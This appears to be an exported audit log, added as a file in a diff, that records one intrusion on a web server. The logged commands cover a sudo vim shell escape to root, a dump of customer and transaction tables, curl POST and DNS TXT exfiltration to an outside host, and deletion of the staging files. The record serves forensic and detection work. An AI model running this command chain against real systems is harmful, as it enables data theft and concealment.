@@ -1,0 +1,57 @@
+Exported from SRV-WEB-01 (10.10.20.10) via: ausearch -i -ts 11/10/2026 11:42:00 -te 11/10/2026 11:54:00 (UTC)
+
+type=PROCTITLE msg=audit(2026-11-10 11:43:02.114:4812) : proctitle=sudo -l
+type=EXECVE msg=audit(2026-11-10 11:43:02.114:4812) : argc=2 a0=sudo a1=-l
+type=SYSCALL msg=audit(2026-11-10 11:43:02.114:4812) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2412 pid=2419 auid=dev_admin uid=dev_admin gid=dev_admin euid=root suid=root tty=pts1 ses=24 comm=sudo exe=/usr/bin/sudo key=priv_esc
+
+type=PROCTITLE msg=audit(2026-11-10 11:44:15.308:4820) : proctitle=sudo /usr/bin/vim -c :!/bin/sh
+type=EXECVE msg=audit(2026-11-10 11:44:15.308:4820) : argc=4 a0=sudo a1=/usr/bin/vim a2=-c a3=:!/bin/sh
+type=SYSCALL msg=audit(2026-11-10 11:44:15.308:4820) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2412 pid=2423 auid=dev_admin uid=dev_admin gid=dev_admin euid=root suid=root tty=pts1 ses=24 comm=sudo exe=/usr/bin/sudo key=priv_esc
+
+type=PROCTITLE msg=audit(2026-11-10 11:44:15.492:4821) : proctitle=/bin/sh
+type=EXECVE msg=audit(2026-11-10 11:44:15.492:4821) : argc=1 a0=/bin/sh
+type=SYSCALL msg=audit(2026-11-10 11:44:15.492:4821) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2424 pid=2425 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=sh exe=/usr/bin/dash key=root_shell
+
+type=PROCTITLE msg=audit(2026-11-10 11:44:28.041:4824) : proctitle=id
+type=EXECVE msg=audit(2026-11-10 11:44:28.041:4824) : argc=1 a0=id
+type=SYSCALL msg=audit(2026-11-10 11:44:28.041:4824) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2426 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=id exe=/usr/bin/id key=root_cmd
+
+type=PROCTITLE msg=audit(2026-11-10 11:45:10.619:4831) : proctitle=cat /var/www/html/config.php
+type=EXECVE msg=audit(2026-11-10 11:45:10.619:4831) : argc=2 a0=cat a1=/var/www/html/config.php
+type=SYSCALL msg=audit(2026-11-10 11:45:10.619:4831) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2427 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=cat exe=/usr/bin/cat key=web_config_read
+
+type=PROCTITLE msg=audit(2026-11-10 11:46:05.203:4838) : proctitle=mysqldump -u niletech_app --defaults-extra-file=/tmp/.my.cnf niletech_fin customers transactions -r /tmp/.fin_records.sql
+type=EXECVE msg=audit(2026-11-10 11:46:05.203:4838) : argc=8 a0=mysqldump a1=-u a2=niletech_app a3=--defaults-extra-file=/tmp/.my.cnf a4=niletech_fin a5=customers a6=transactions a7=-r a8=/tmp/.fin_records.sql
+type=SYSCALL msg=audit(2026-11-10 11:46:05.203:4838) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2429 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=mysqldump exe=/usr/bin/mysqldump key=db_dump
+
+type=PROCTITLE msg=audit(2026-11-10 11:47:18.774:4845) : proctitle=tar -czf /tmp/.db_dump.tar.gz /tmp/.fin_records.sql /var/www/html/config.php
+type=EXECVE msg=audit(2026-11-10 11:47:18.774:4845) : argc=5 a0=tar a1=-czf a2=/tmp/.db_dump.tar.gz a3=/tmp/.fin_records.sql a4=/var/www/html/config.php
+type=SYSCALL msg=audit(2026-11-10 11:47:18.774:4845) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2431 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=tar exe=/usr/bin/tar key=data_staging
+
+type=PROCTITLE msg=audit(2026-11-10 11:47:42.190:4851) : proctitle=split -b 512k /tmp/.db_dump.tar.gz /tmp/.chunk_
+type=EXECVE msg=audit(2026-11-10 11:47:42.190:4851) : argc=5 a0=split a1=-b a2=512k a3=/tmp/.db_dump.tar.gz a4=/tmp/.chunk_
+type=SYSCALL msg=audit(2026-11-10 11:47:42.190:4851) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2432 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=split exe=/usr/bin/split key=data_staging
+
+type=PROCTITLE msg=audit(2026-11-10 11:48:15.402:4859) : proctitle=curl -s -X POST -H Host: cdn-update-check.net -H Transfer-Encoding: chunked --data-binary @/tmp/.chunk_aa http://203.0.113.88/api/v1/sync
+type=EXECVE msg=audit(2026-11-10 11:48:15.402:4859) : argc=11 a0=curl a1=-s a2=-X a3=POST a4=-H a5=Host: cdn-update-check.net a6=-H a7=Transfer-Encoding: chunked a8=--data-binary a9=@/tmp/.chunk_aa a10=http://203.0.113.88/api/v1/sync
+type=SYSCALL msg=audit(2026-11-10 11:48:15.402:4859) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2433 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=curl exe=/usr/bin/curl key=exfil_http
+
+type=PROCTITLE msg=audit(2026-11-10 11:48:58.017:4864) : proctitle=curl -s -X POST -H Host: cdn-update-check.net -H Transfer-Encoding: chunked --data-binary @/tmp/.chunk_ab http://203.0.113.88/api/v1/sync
+type=EXECVE msg=audit(2026-11-10 11:48:58.017:4864) : argc=11 a0=curl a1=-s a2=-X a3=POST a4=-H a5=Host: cdn-update-check.net a6=-H a7=Transfer-Encoding: chunked a8=--data-binary a9=@/tmp/.chunk_ab a10=http://203.0.113.88/api/v1/sync
+type=SYSCALL msg=audit(2026-11-10 11:48:58.017:4864) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2434 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=curl exe=/usr/bin/curl key=exfil_http
+
+type=PROCTITLE msg=audit(2026-11-10 11:49:40.885:4869) : proctitle=curl -s -X POST -H Host: cdn-update-check.net -H Transfer-Encoding: chunked --data-binary @/tmp/.chunk_ac http://203.0.113.88/api/v1/sync
+type=EXECVE msg=audit(2026-11-10 11:49:40.885:4869) : argc=11 a0=curl a1=-s a2=-X a3=POST a4=-H a5=Host: cdn-update-check.net a6=-H a7=Transfer-Encoding: chunked a8=--data-binary a9=@/tmp/.chunk_ac a10=http://203.0.113.88/api/v1/sync
+type=SYSCALL msg=audit(2026-11-10 11:49:40.885:4869) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2435 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=curl exe=/usr/bin/curl key=exfil_http
+
+type=PROCTITLE msg=audit(2026-11-10 11:50:22.511:4875) : proctitle=dig +short 6e696c65746563682d64622d3031.cdn-update-check.net TXT
+type=EXECVE msg=audit(2026-11-10 11:50:22.511:4875) : argc=4 a0=dig a1=+short a2=6e696c65746563682d64622d3031.cdn-update-check.net a3=TXT
+type=SYSCALL msg=audit(2026-11-10 11:50:22.511:4875) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2436 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=dig exe=/usr/bin/dig key=exfil_dns
+
+type=PROCTITLE msg=audit(2026-11-10 11:51:05.138:4880) : proctitle=dig +short 34663832613963313037.cdn-update-check.net TXT
+type=EXECVE msg=audit(2026-11-10 11:51:05.138:4880) : argc=4 a0=dig a1=+short a2=34663832613963313037.cdn-update-check.net a3=TXT
+type=SYSCALL msg=audit(2026-11-10 11:51:05.138:4880) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2437 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=dig exe=/usr/bin/dig key=exfil_dns
+
+type=PROCTITLE msg=audit(2026-11-10 11:52:10.749:4888) : proctitle=rm -f /tmp/.fin_records.sql /tmp/.my.cnf /tmp/.chunk_aa /tmp/.chunk_ab /tmp/.chunk_ac
+type=EXECVE msg=audit(2026-11-10 11:52:10.749:4888) : argc=7 a0=rm a1=-f a2=/tmp/.fin_records.sql a3=/tmp/.my.cnf a4=/tmp/.chunk_aa a5=/tmp/.chunk_ab a6=/tmp/.chunk_ac
+type=SYSCALL msg=audit(2026-11-10 11:52:10.749:4888) : arch=x86_64 syscall=execve success=yes exit=0 ppid=2425 pid=2438 auid=dev_admin uid=root gid=root euid=root suid=root tty=pts1 ses=24 comm=rm exe=/usr/bin/rm key=anti_forensics
